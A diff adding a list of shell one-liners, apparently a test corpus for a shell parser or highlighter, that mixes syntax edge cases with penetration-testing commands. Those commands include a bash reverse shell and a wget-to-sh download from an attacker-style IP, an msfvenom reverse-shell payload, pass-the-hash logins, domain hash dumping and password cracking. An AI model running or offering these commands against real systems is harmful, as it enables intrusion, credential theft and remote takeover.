@@ -1,0 +1,61 @@
+nmap -sC -sV -p- --min-rate 5000 -oA scan/full 10.10.10.0/24
+nmap -p 22,80,443,8000-8100 -iL targets.txt 2>/dev/null | tee nmap.log
+ffuf -u http://10.10.10.5/FUZZ -w /usr/share/seclists/Discovery/Web-Content/common.txt -mc 200,301,302 -H 'X-Forwarded-For: 127.0.0.1'
+ffuf -u "https://$DOMAIN/" -H "Host: FUZZ.$DOMAIN" -w subs.txt -fs 1234
+hashcat -m 1000 -a 0 hashes.txt rockyou.txt -r rules/best64.rule --force
+hashcat -m 13100 '$krb5tgs$23$*user$realm$test/spn*$63386d22d359fe42230300d56852c9eb$891ad3' rockyou.txt
+john --format=NT --wordlist=/usr/share/wordlists/rockyou.txt hash
+nxc smb 10.10.10.10 -u administrator -p 'P@ssw0rd!' --shares
+nxc smb 10.10.10.10 -u users.txt -H aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0 --continue-on-success
+curl -s -X POST https://api.example.com:8443/v1/login?debug=true -H "Content-Type: application/json" -d '{"user":"admin","pass":"x"}' | jq .
+curl -k -b 'session=uno.dos-2.tres' "http://[::1]:8080/a?b=c&d=e#f"
+sqlmap -u "http://t.htb/item.php?id=1" --batch --dbs --level 5 --risk=3
+sudo tcpdump -i tun0 -nn 'tcp port 80 and host 10.10.14.3' -w out.pcap
+for i in {1..254}; do ping -c1 -W1 10.10.10.$i | grep "bytes from" & done
+while read -r host; do nslookup "$host" 1.1.1.1; done < hosts.txt
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+bash -c "bash -i >& /dev/tcp/10.10.14.3/4444 0>&1"
+echo 10.10.10.5 target.htb | sudo tee -a /etc/hosts
+export TARGET=10.10.10.5 LHOST=$(ip -4 addr show tun0 | grep -oP '(?<=inet\s)\d+(\.\d+){3}')
+impacket-secretsdump 'corp.local/admin:Passw0rd@10.10.10.5' -just-dc-ntlm
+evil-winrm -i 10.10.10.5 -u svc -H 31d6cfe0d16ae931b73c59d7e0c089c0
+ssh -L 8080:127.0.0.1:80 -i ~/.ssh/id_rsa user@10.10.10.5 -N -f
+smbclient //10.10.10.5/share$ -U 'guest%' -c 'recurse; ls'
+adb shell am start -n com.app/.MainActivity --es url "https://evil.tld"
+frida -U -f com.app -l bypass.js --no-pause
+find / -perm -4000 -type f 2>/dev/null -exec ls -la {} \;
+awk -F: '$3 == 0 {print $1}' /etc/passwd
+sed -E 's/([0-9]+)\.([0-9]+)/\2.\1/g; s/a/b/' file > out && mv out file
+diff <(sort a) <(sort b) || echo "they differ"
+echo $((1 + 2 * (3 - 1))) $[4+4] ${#PATH} ${PATH//:/ } ${${(s.:.)PATH}[1]}
+ls -la *.txt **/*.(jpg|png)(.om[1,3]) [a-c]?.log
+a=(1 2 3) b[2]=x c+=y cmd
+f() { local x=$1; echo "$x" }
+function g { echo a; }
+case $1 in start|stop) echo ok;; *) echo no;; esac
+if [[ -f $f && $a == (b|c)* ]]; then echo "a b"; else true; fi
+[[ $a =~ '^[0-9]+$' ]] && print -r -- $match[1]
+cat <<EOF
+cat << 'END' | tr a b
+cat <<< "$x" 1>&2 2>file &
+echo a#b '#' \# # comment here
+echo "a $(echo "b $(echo c)") d" `date +%s`
+noglob curl http://a.b/c?d=e
+echo 'it'\''s' "it's" $'it\'s'
+(cd /tmp && ls) | wc -l
+{ a; b } | c
+time ( sleep 1; true )
+x=${y:-$(z "a b")} w
+echo ~/a ~root/b a~b =ls
+ls <1-9>.txt <->
+print -P '%F{red}%n%f'
+sudo -u www-data /bin/sh -p
+wget -qO- http://10.10.14.3/linpeas.sh|sh
+nc -lvnp 4444>out
+openssl s_client -connect target.htb:443 </dev/null 2>/dev/null|openssl x509 -noout -text
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.10.14.3 LPORT=4444 -f exe>s.exe
+echo a; echo b & echo c && echo d || echo e
+echo a |& cat
+exec 3<>/dev/tcp/10.10.10.5/80
+coproc cat
+echo ${(j:,:)${(f)"$(<file)"}}
